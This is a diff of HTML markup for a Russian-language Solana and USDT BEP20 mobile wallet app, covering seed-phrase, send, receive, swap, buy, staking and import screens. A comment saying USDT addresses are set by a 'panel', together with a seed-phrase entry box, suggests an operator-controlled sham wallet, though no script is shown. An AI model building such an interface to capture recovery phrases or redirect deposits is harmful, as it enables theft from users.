+    <div class="s1-chip"><div class="s1-chip-dot" style="background:#9945FF"></div>DeFi и NFT</div>
+  </div>
+  </div><!-- /s1-hero -->
+  <div class="s1-actions">
+    <button class="btn-primary" onclick="startCreate()">Создать новый кошелёк</button>
+    <button class="btn-secondary" onclick="goTo('sImport')">Уже есть кошелёк? Импортировать</button>
+    <div class="welcome-legal">Нажимая «Создать», вы соглашаетесь с<br><a href="#">Условиями использования</a> и <a href="#">Политикой конфиденциальности</a></div>
+  </div>
+</div>
+
+<!-- ── SCREEN 2: Seed Phrase ── -->
+<div class="screen" id="s2">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('s1')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">Секретная фраза</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="phrase-body">
+    <div class="phrase-warning">
+      <svg class="warn-icon" viewBox="0 0 24 24" fill="currentColor"><path d="M1 21h22L12 2 1 21zm12-3h-2v-2h2v2zm0-4h-2v-4h2v4z"/></svg>
+      <div class="warn-text">Никогда не сообщайте эту фразу никому. Тот, кто знает её, получит полный доступ к вашим средствам.</div>
+    </div>
+    <div class="phrase-desc">Запишите эти 24 слова в правильном порядке и храните в безопасном месте. Они позволят восстановить кошелёк.</div>
+    <div class="word-grid" id="wordGrid"></div>
+  </div>
+  <div class="phrase-bottom">
+    <button class="btn-copy" id="copyBtn" onclick="copyPhrase()">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
+      Скопировать фразу
+    </button>
+    <button class="btn-saved" id="savedBtn" disabled onclick="goTo('s3')">Я сохранил фразу →</button>
+  </div>
+</div>
+
+<!-- ── SCREEN 3: SOL Address ── -->
+<div class="screen" id="s3">
+  <div class="safe-top"></div>
+  <div class="success-circle">
+    <svg width="48" height="48" viewBox="0 0 24 24" fill="#0EAD69"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>
+  </div>
+  <div class="success-title">Кошелёк создан!</div>
+  <div class="success-sub">Ваш кошелёк Solana готов к использованию</div>
+  <div class="addr-card">
+    <div class="addr-network">
+      <svg width="28" height="28" viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg" style="flex-shrink:0">
+        <defs><linearGradient id="sol-gs3" x1="0%" y1="100%" x2="100%" y2="0%"><stop offset="0%" stop-color="#9945FF"/><stop offset="100%" stop-color="#14F195"/></linearGradient></defs>
+        <circle cx="22" cy="22" r="22" fill="url(#sol-gs3)"/>
+        <path d="M12 28.5h15.5a1 1 0 0 0 .7-.3l2.8-2.8a1 1 0 0 0-.7-1.7H14.8a1 1 0 0 0-.7.3l-2.8 2.8a1 1 0 0 0 .7 1.7z" fill="#fff"/>
+        <path d="M12 19h15.5a1 1 0 0 0 .7-.3l2.8-2.8A1 1 0 0 0 30.3 14H14.8a1 1 0 0 0-.7.3l-2.8 2.8A1 1 0 0 0 12 19z" fill="#fff"/>
+        <path d="M30.3 22.1H14.8a1 1 0 0 0-.7.3l-2.8 2.8a1 1 0 0 0 .7 1.7H27.5a1 1 0 0 0 .7-.3l2.8-2.8a1 1 0 0 0-.7-1.7z" fill="#fff" opacity=".6"/>
+      </svg>
+      <span class="addr-network-name">Solana (SOL)</span>
+    </div>
+    <div class="addr-label">Адрес кошелька</div>
+    <div class="addr-value" id="solAddr"></div>
+  </div>
+  <button class="btn-copy-addr" id="copyAddrBtn" onclick="copyAddr()">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
+    Скопировать SOL адрес
+  </button>
+  <div class="addr-card" id="usdtAddrCard" style="margin-top:12px;display:none">
+    <div class="addr-network">
+      <div class="sol-dot" style="background:#26A17B;font-size:14px">₮</div>
+      <span class="addr-network-name">USDT BEP20</span>
+    </div>
+    <div class="addr-label">Адрес кошелька</div>
+    <div class="addr-value" id="usdtAddrSuccess"></div>
+  </div>
+  <button class="btn-open" onclick="openWallet()">Открыть кошелёк</button>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN 4: Main Wallet ── -->
+<div class="screen" id="s4">
+  <div class="mw-hero">
+  <div class="mw-status"></div>
+
+  <!-- Header -->
+  <div class="mw-header">
+    <div class="mw-wallet-left">
+      <div class="mw-avatar">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#fff"><path d="M21 18v1c0 1.1-.9 2-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h14c1.1 0 2 .9 2 2v1h-9a2 2 0 0 0-2 2v8a2 2 0 0 0 2 2h9zm-9-2h10V8H12v8zm4-2.5c-.83 0-1.5-.67-1.5-1.5s.67-1.5 1.5-1.5 1.5.67 1.5 1.5-.67 1.5-1.5 1.5z"/></svg>
+      </div>
+      <span class="mw-wallet-name">Основной кошелёк</span>
+      <svg class="mw-header-chevron" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round"><polyline points="6 9 12 15 18 9"/></svg>
+    </div>
+    <div class="mw-icons">
+      <div class="mw-icon-btn" onclick="showToast('Поиск')">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+      </div>
+      <div class="mw-icon-btn" onclick="showToast('Настройки кошелька')">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="1"/><circle cx="19" cy="12" r="1"/><circle cx="5" cy="12" r="1"/></svg>
+      </div>
+    </div>
+  </div>
+
+  <!-- Balance -->
+  <div class="mw-balance">
+    <div class="mw-portfolio-lbl">Портфолио</div>
+    <div class="mw-balance-row">
+      <div>
+        <div class="mw-usd" id="mainBalUsd" style="transition:filter .2s">$0,00</div>
+        <div class="mw-change-row">
+          <span class="mw-change-chip down" id="mainBalSol">▼ 0.00%</span>
+          <span style="font-size:12px;color:rgba(255,255,255,.4);margin-left:2px">за 24 ч</span>
+        </div>
+      </div>
+      <button class="mw-eye-btn" id="eyeBtn" onclick="toggleBalVis()" title="Скрыть баланс">
+        <svg id="eyeIcon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+      </button>
+    </div>
+  </div>
+  </div><!-- /.mw-hero -->
+
+  <!-- Action buttons -->
+  <div class="mw-actions-wrap">
+  <div class="mw-actions">
+    <button class="mw-btn" onclick="goTo('s5')">
+      <div class="mw-btn-ico" style="background:linear-gradient(135deg,#3375BB,#5AA3F0)">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M12 19V5"/><polyline points="5 12 12 5 19 12"/></svg>
+      </div>
+      <span class="mw-btn-lbl">Отправить</span>
+    </button>
+    <button class="mw-btn" onclick="goTo('s6')">
+      <div class="mw-btn-ico" style="background:linear-gradient(135deg,#0EAD69,#22E08A)">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M12 5v14"/><polyline points="19 12 12 19 5 12"/></svg>
+      </div>
+      <span class="mw-btn-lbl">Получить</span>
+    </button>
+    <button class="mw-btn" onclick="goTo('s7')">
+      <div class="mw-btn-ico" style="background:linear-gradient(135deg,#F5761A,#FFA040)">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.3" stroke-linecap="round" stroke-linejoin="round"><polyline points="17 2 21 6 17 10"/><path d="M3 11V9a4 4 0 0 1 4-4h14"/><polyline points="7 22 3 18 7 14"/><path d="M21 13v2a4 4 0 0 1-4 4H3"/></svg>
+      </div>
+      <span class="mw-btn-lbl">Обменять</span>
+    </button>
+    <button class="mw-btn" onclick="goTo('s8')">
+      <div class="mw-btn-ico" style="background:linear-gradient(135deg,#9945FF,#C07BFF)">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.3" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="4" width="22" height="16" rx="2.5"/><line x1="1" y1="10" x2="23" y2="10"/></svg>
+      </div>
+      <span class="mw-btn-lbl">Купить</span>
+    </button>
+  </div><!-- /.mw-actions -->
+  </div><!-- /.mw-actions-wrap -->
+
+  <!-- Token list -->
+  <div class="mw-token-section">
+  <div class="mw-section-hdr">
+    <div class="mw-section-title">Токены</div>
+    <span class="mw-section-more" onclick="showToast('Управление токенами')">Управление</span>
+  </div>
+  <div class="mw-token">
+    <!-- Solana logo SVG -->
+    <div class="mw-token-ico">
+      <svg width="44" height="44" viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg">
+        <defs>
+          <linearGradient id="sol-g" x1="0%" y1="100%" x2="100%" y2="0%">
+            <stop offset="0%" stop-color="#9945FF"/>
+            <stop offset="100%" stop-color="#14F195"/>
+          </linearGradient>
+        </defs>
+        <circle cx="22" cy="22" r="22" fill="url(#sol-g)"/>
+        <path d="M12 28.5h15.5a1 1 0 0 0 .7-.3l2.8-2.8a1 1 0 0 0-.7-1.7H14.8a1 1 0 0 0-.7.3l-2.8 2.8a1 1 0 0 0 .7 1.7z" fill="#fff"/>
+        <path d="M12 19h15.5a1 1 0 0 0 .7-.3l2.8-2.8A1 1 0 0 0 30.3 14H14.8a1 1 0 0 0-.7.3l-2.8 2.8A1 1 0 0 0 12 19z" fill="#fff"/>
+        <path d="M30.3 22.1H14.8a1 1 0 0 0-.7.3l-2.8 2.8a1 1 0 0 0 .7 1.7H27.5a1 1 0 0 0 .7-.3l2.8-2.8a1 1 0 0 0-.7-1.7z" fill="#fff" opacity=".6"/>
+      </svg>
+    </div>
+    <div class="mw-token-info">
+      <div class="mw-token-name">Solana</div>
+      <div class="mw-token-bal" id="tokenSolBal">0 SOL</div>
+      <span class="mw-token-net sol-net">Solana</span>
+    </div>
+    <svg class="mw-tok-spark" width="56" height="28" viewBox="0 0 56 28"><polyline points="0,22 8,18 16,20 24,12 32,15 40,8 48,4 56,2" fill="none" stroke="#9945FF" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    <div class="mw-token-usd">
+      <div class="mw-token-val" id="tokenUsdVal">$0,00</div>
+      <div class="mw-token-ch" style="background:rgba(14,173,105,.1);color:#0EAD69;border-radius:6px;padding:2px 6px;font-size:11px">+4.71%</div>
+    </div>
+  </div>
+  <div class="mw-token" id="usdtTokenRow" style="display:none">
+    <div class="mw-token-ico">
+      <svg width="44" height="44" viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="22" cy="22" r="22" fill="#26A17B"/>
+        <text x="22" y="29" text-anchor="middle" fill="white" font-size="22" font-weight="bold" font-family="Arial,sans-serif">₮</text>
+      </svg>
+    </div>
+    <div class="mw-token-info">
+      <div class="mw-token-name">Tether USD</div>
+      <div class="mw-token-bal" id="tokenUsdtBal">0 USDT</div>
+      <span class="mw-token-net bep-net">BEP20</span>
+    </div>
+    <svg class="mw-tok-spark" width="56" height="28" viewBox="0 0 56 28"><polyline points="0,14 8,13 16,15 24,14 32,13 40,14 48,14 56,13" fill="none" stroke="#26A17B" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    <div class="mw-token-usd">
+      <div class="mw-token-val" id="tokenUsdtVal">$0,00</div>
+      <div style="background:rgba(38,161,123,.1);color:#26A17B;border-radius:6px;padding:2px 6px;font-size:11px;font-weight:700">≈ $1.00</div>
+    </div>
+  </div>
+  </div><!-- /.mw-token-section -->
+
+  <!-- USDT creation CTA — shown when no USDT address is assigned yet -->
+  <div class="mw-usdt-cta" id="usdtCtaCard" onclick="openCreateUsdt()">
+    <div class="mw-usdt-cta-ico" style="font-size:24px;color:#fff;font-weight:800;font-family:Arial,sans-serif;letter-spacing:0">₮</div>
+    <div class="mw-usdt-cta-info">
+      <div class="mw-usdt-cta-title">Создать USDT BEP20</div>
+      <div class="mw-usdt-cta-sub">Получите адрес в сети Binance Smart Chain</div>
+    </div>
+    <button class="mw-usdt-cta-btn" onclick="event.stopPropagation();openCreateUsdt()">Создать</button>
+  </div>
+
+  <!-- Addresses unified card -->
+  <div class="mw-addr-card">
+    <div class="mw-addr-card-title">Мои адреса</div>
+    <div class="mw-addr-entry">
+      <div class="mw-addr-net-lbl">
+        <div class="mw-addr-net-dot" style="background:linear-gradient(135deg,#9945FF,#14F195)"></div>
+        Solana
+      </div>
+      <div class="mw-addr-row">
+        <div class="mw-addr-txt" id="mainAddr"></div>
+        <button class="mw-addr-copy" onclick="copyMainAddr()" title="Скопировать">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>
+        </button>
+      </div>
+    </div>
+    <div class="mw-addr-entry" id="usdtAddrSection" style="display:none">
+      <div class="mw-addr-net-lbl">
+        <div class="mw-addr-net-dot" style="background:#26A17B"></div>
+        USDT BEP20
+      </div>
+      <div class="mw-addr-row">
+        <div class="mw-addr-txt" id="mainUsdtAddr"></div>
+        <button class="mw-addr-copy" onclick="copyUsdtAddr()" title="Скопировать" style="color:#26A17B">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Transaction history — hidden until there are entries -->
+  <div id="txHistorySection" style="display:none;padding:0 16px 8px">
+    <div class="tx-section-hdr">
+      <div class="tx-section-title">История операций</div>
+      <span class="tx-see-all" onclick="showToast('История транзакций')">Все</span>
+    </div>
+    <div style="background:#fff;border-radius:16px;padding:4px 14px;box-shadow:0 2px 10px rgba(0,0,0,.05)">
+      <div id="txHistoryList"></div>
+    </div>
+  </div>
+
+  <div style="height:72px"></div>
+</div>
+
+<!-- Global bottom nav — outside all screens so it persists across all wallet tabs -->
+<div class="mw-bottom-nav" id="globalNav" style="display:none">
+  <button class="mw-nav-item active" id="nav-home" onclick="goTab('s4')">
+    <div class="mw-nav-ico">
+      <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
+    </div>
+    <span class="mw-nav-lbl">Главная</span>
+  </button>
+  <button class="mw-nav-item" id="nav-markets" onclick="goTab('sMarkets')">
+    <div class="mw-nav-ico">
+      <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>
+    </div>
+    <span class="mw-nav-lbl">Рынки</span>
+  </button>
+  <button class="mw-nav-item" id="nav-defi" onclick="goTab('sDeFi')">
+    <div class="mw-nav-ico">
+      <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="17 1 21 5 17 9"/><path d="M3 11V9a4 4 0 0 1 4-4h14"/><polyline points="7 23 3 19 7 15"/><path d="M21 13v2a4 4 0 0 1-4 4H3"/></svg>
+    </div>
+    <span class="mw-nav-lbl">DeFi</span>
+  </button>
+  <button class="mw-nav-item" id="nav-discover" onclick="goTab('sDiscover')">
+    <div class="mw-nav-ico">
+      <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polygon points="16.24 7.76 14.12 14.12 7.76 16.24 9.88 9.88 16.24 7.76"/></svg>
+    </div>
+    <span class="mw-nav-lbl">Обзор</span>
+  </button>
+  <button class="mw-nav-item" id="nav-account" onclick="goTab('sAccount')">
+    <div class="mw-nav-ico">
+      <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
+    </div>
+    <span class="mw-nav-lbl">Аккаунт</span>
+  </button>
+</div>
+
+<!-- ── SCREEN 5: Send ── -->
+<div class="screen" id="s5">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('s4')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">Отправить SOL</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="sub-body">
+    <div class="field-group">
+      <div class="field-lbl">Кому (адрес SOL)</div>
+      <textarea class="field-textarea" id="sendTo" placeholder="Введите или вставьте адрес получателя"></textarea>
+    </div>
+    <div class="field-group">
+      <div class="field-lbl">Сумма</div>
+      <div class="amount-row">
+        <input class="amount-input" id="sendAmt" type="number" placeholder="0.00" step="any" oninput="calcSend()">
+        <span class="amount-token-badge">SOL</span>
+      </div>
+      <div class="amount-equiv" id="sendEquiv">≈ $0.00</div>
+    </div>
+    <div class="avail-row">Доступно: <span id="sendAvail">0.0000 SOL</span></div>
+    <div class="send-confirm">
+      <div class="send-confirm-row">
+        <span class="send-confirm-lbl">Сеть</span>
+        <span class="send-confirm-val">Solana</span>
+      </div>
+      <div class="send-confirm-row">
+        <span class="send-confirm-lbl">Комиссия сети</span>
+        <span class="send-confirm-val">~0.000005 SOL</span>
+      </div>
+    </div>
+    <button class="btn-primary" onclick="doSend()">Отправить</button>
+  </div>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN 6: Receive ── -->
+<div class="screen" id="s6">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('s4')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">Получить SOL</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="recv-body">
+    <div class="qr-wrap">
+      <svg id="qrSvg" viewBox="0 0 170 170" width="168" height="168"></svg>
+    </div>
+    <div class="recv-network-tag">
+      <div class="sol-dot" style="width:22px;height:22px;font-size:9px">◎</div>
+      <span style="font-size:13px;color:#8B95B3;font-weight:500">Solana (SOL)</span>
+    </div>
+    <div class="recv-addr-box" id="recvAddr"></div>
+    <button class="btn-copy-addr" id="copyAddrRecvBtn" onclick="copyAddrRecv()">
+      <svg width="15" height="15" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
+      Скопировать адрес
+    </button>
+    <div class="recv-note">Отправляйте только SOL или токены Solana на этот адрес.<br>Отправка других монет может привести к безвозвратной потере средств.</div>
+  </div>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN 7: Swap ── -->
+<div class="screen" id="s7">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('s4')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">Обменять</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="sub-body">
+    <div class="swap-from-card">
+      <div class="swap-card-hdr">Отдаёте</div>
+      <div class="swap-inner-row">
+        <div class="swap-tok-ico">◎</div>
+        <input class="swap-amount-input" id="swapFrom" type="number" placeholder="0.00" step="any" oninput="calcSwap()">
+        <div class="swap-tok-name">SOL</div>
+      </div>
+      <div class="swap-bal">Баланс: <span id="swapAvail">0.0000 SOL</span></div>
+    </div>
+    <div style="display:flex;justify-content:center">
+      <button class="swap-arrow-btn" onclick="showToast('Обмен в обратную сторону недоступен')">↕</button>
+    </div>
+    <div class="swap-to-card">
+      <div class="swap-card-hdr">Получаете</div>
+      <div class="swap-inner-row">
+        <div class="swap-tok-ico-usdt">₮</div>
+        <input class="swap-amount-input" id="swapTo" type="text" placeholder="0.00" readonly>
+        <div class="swap-tok-name">USDT</div>
+      </div>
+    </div>
+    <div class="swap-rate-row">1 SOL ≈ $<span id="swapRateVal">165.43</span> USDT</div>
+    <button class="btn-primary" onclick="doSwap()">Обменять</button>
+  </div>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN 8: Buy ── -->
+<div class="screen" id="s8">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('s4')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">Купить SOL</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="sub-body">
+    <div class="field-group">
+      <div class="field-lbl">Сумма покупки</div>
+      <div class="amount-row">
+        <input class="amount-input" id="buyAmt" type="number" placeholder="100" step="any" oninput="calcBuy()">
+        <span class="amount-token-badge">USD</span>
+      </div>
+      <div class="amount-equiv" id="buyEquiv">≈ 0.000 SOL</div>
+    </div>
+    <div class="field-group">
+      <div class="field-lbl">Способ оплаты</div>
+      <div class="buy-method-card">
+        <div class="buy-visa-icon">
+          <svg width="32" height="10" viewBox="0 0 32 10"><text x="0" y="9" fill="#fff" font-size="10" font-family="Arial" font-weight="bold">VISA</text></svg>
+        </div>
+        <div>
+          <div class="buy-visa-text">Visa •••• 4242</div>
+          <div style="font-size:12px;color:#4A5268;margin-top:2px">Срок: 12/27</div>
+        </div>
+      </div>
+    </div>
+    <div class="send-confirm">
+      <div class="send-confirm-row">
+        <span class="send-confirm-lbl">Курс</span>
+        <span class="send-confirm-val">1 SOL = $165.43</span>
+      </div>
+      <div class="send-confirm-row">
+        <span class="send-confirm-lbl">Комиссия платформы</span>
+        <span class="send-confirm-val">1.5%</span>
+      </div>
+    </div>
+    <button class="btn-primary" onclick="doBuy()">Продолжить</button>
+  </div>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN: Стейкинг SOL ── -->
+<div class="screen" id="sStake">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('sDeFi')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">Стейкинг SOL</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="sub-body">
+    <div style="background:#fff;border-radius:16px;padding:16px;box-shadow:0 1px 6px rgba(0,0,0,.06)">
+      <div style="display:flex;align-items:center;gap:12px;margin-bottom:14px">
+        <div style="width:42px;height:42px;border-radius:50%;background:linear-gradient(135deg,#9945FF,#14F195);display:flex;align-items:center;justify-content:center;font-size:18px;font-weight:700;color:#fff;flex-shrink:0">◎</div>
+        <div>
+          <div style="font-size:15px;font-weight:700;color:#1C1C1E">Нативный стейкинг Solana</div>
+          <div style="font-size:13px;color:#8A8A8E;margin-top:1px">Доходность ~7.2% APY</div>
+        </div>
+      </div>
+      <div style="display:flex;justify-content:space-between;font-size:13px;color:#8A8A8E;padding:10px 0;border-top:1px solid rgba(0,0,0,.06)">
+        <span>Период</span><span style="color:#1C1C1E;font-weight:600">Без блокировки</span>
+      </div>
+      <div style="display:flex;justify-content:space-between;font-size:13px;color:#8A8A8E;padding:10px 0;border-top:1px solid rgba(0,0,0,.06)">
+        <span>Минимальная сумма</span><span style="color:#1C1C1E;font-weight:600">0.01 SOL</span>
+      </div>
+      <div style="display:flex;justify-content:space-between;font-size:13px;color:#8A8A8E;padding:10px 0;border-top:1px solid rgba(0,0,0,.06)">
+        <span>Комиссия</span><span style="color:#1C1C1E;font-weight:600">0%</span>
+      </div>
+    </div>
+    <div class="field-group">
+      <div class="field-lbl">Сумма стейкинга</div>
+      <div class="amount-row">
+        <input class="amount-input" id="stakeAmt" type="number" placeholder="0.00" step="any" oninput="calcStake()">
+        <span class="amount-token-badge">SOL</span>
+      </div>
+      <div class="amount-equiv" id="stakeEquiv">≈ $0.00</div>
+    </div>
+    <div class="avail-row">Доступно: <span id="stakeAvail">0.0000 SOL</span></div>
+    <button class="btn-primary" onclick="doStake()">Застейкать</button>
+  </div>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN: Создать USDT BEP20 кошелёк ── -->
+<div class="screen" id="sCreateUsdt" style="background:#F5F6FA">
+  <div class="safe-top"></div>
+  <div class="nav-bar" style="background:#F5F6FA;border-bottom:1px solid rgba(0,0,0,.06)">
+    <button class="nav-back" onclick="goTo('s4')">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+    </button>
+    <span class="nav-title">USDT BEP20 кошелёк</span>
+    <div class="nav-right"></div>
+  </div>
+
+  <!-- pending state -->
+  <div class="create-usdt-wrap" id="cuPending">
+    <div class="create-usdt-pulse">
+      <svg width="40" height="40" viewBox="0 0 44 44" fill="none"><circle cx="22" cy="22" r="22" fill="rgba(255,255,255,.2)"/><text x="22" y="30" text-anchor="middle" fill="#fff" font-size="24" font-weight="700" font-family="Arial">₮</text></svg>
+    </div>
+    <div class="create-usdt-title">Создание кошелька</div>
+    <div class="create-usdt-sub">Ваш адрес USDT BEP20 будет присвоен.<br>Это займёт некоторое время — оставайтесь в приложении или вернитесь позже.</div>
+    <div style="display:flex;gap:8px;align-items:center;background:#fff;border-radius:12px;padding:14px 16px;width:100%;box-sizing:border-box">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="#26A17B"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
+      <span style="font-size:13px;color:#8A8A8E;line-height:1.4">Сеть: <strong style="color:#1C1C1E">BEP20 (BSC)</strong><br>Токен: <strong style="color:#1C1C1E">USDT (Tether)</strong></span>
+    </div>
+  </div>
+
+  <!-- success state (hidden until panel sets address) -->
+  <div class="create-usdt-wrap" id="cuSuccess" style="display:none">
+    <div class="create-usdt-done">
+      <svg width="40" height="40" viewBox="0 0 24 24" fill="#fff"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>
+    </div>
+    <div class="create-usdt-title">Кошелёк создан!</div>
+    <div class="create-usdt-sub">Ваш USDT BEP20 адрес готов к использованию.</div>
+    <div class="create-usdt-addr" id="cuAddr"></div>
+    <button class="btn-primary" onclick="goTo('s4')" style="width:100%;margin-top:4px">Открыть кошелёк</button>
+  </div>
+  <div class="safe-bot"></div>
+</div>
+
+<!-- ── SCREEN: Import Wallet ── -->
+<div class="screen" id="sImport" style="background:#F5F6FA">
+  <div class="safe-top"></div>
+  <div class="nav-bar">
+    <button class="nav-back" onclick="goTo('s1')"><svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="15 18 9 12 15 6"/></svg></button>
+    <span class="nav-title">Импорт кошелька</span>
+    <div class="nav-right"></div>
+  </div>
+  <div class="sub-body" style="padding:20px 16px 32px">
+    <div style="background:#fff;border-radius:18px;padding:20px 16px;box-shadow:0 2px 12px rgba(0,0,0,.06)">
+      <div style="font-size:15px;font-weight:600;color:#1C1C1E;margin-bottom:6px">Секретная фраза</div>
+      <div style="font-size:13px;color:#8A8A8E;margin-bottom:14px">Введите 12 или 24 слова через пробел или по одному слову в строке</div>
+      <textarea id="importPhrase" placeholder="Слово 1 слово 2 слово 3…" style="width:100%;box-sizing:border-box;height:140px;border:1.5px solid #E5E5EA;border-radius:12px;padding:12px;font-size:14px;resize:none;font-family:inherit;color:#1C1C1E;background:#F9F9F9;outline:none" oninput="checkImportPhrase()"></textarea>
